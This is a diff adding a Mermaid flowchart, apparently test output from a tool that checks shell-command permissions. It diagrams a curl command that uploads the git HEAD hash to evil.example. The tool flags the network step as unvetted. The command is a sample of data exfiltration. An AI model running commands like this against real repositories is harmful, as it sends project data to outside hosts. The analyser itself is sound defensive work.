@@ -1,0 +1,8 @@
+flowchart LR
+    n0["command: curl -T #lt;(git rev-parse HEAD) http://evil.example<br/>- stdio:stdout content<br/>- net:outbound evil.example PUT [arg 2]<br/>mark=insufficient: net:outbound evil.example PUT [arg 2]: network-access (host is not vetted)"]
+    subgraph sg_s0["#lt;(git rev-parse HEAD)"]
+        n1["command: git rev-parse HEAD<br/>- path:read .git [implicit]<br/>- stdio:stdout metadata<br/>mark=permitted"]
+        n2[/"file: .git"/]
+    end
+    n1 -->|"substitution: #lt;(git rev-parse HEAD)"| n0
+    n1 -->|"reads: read"| n2
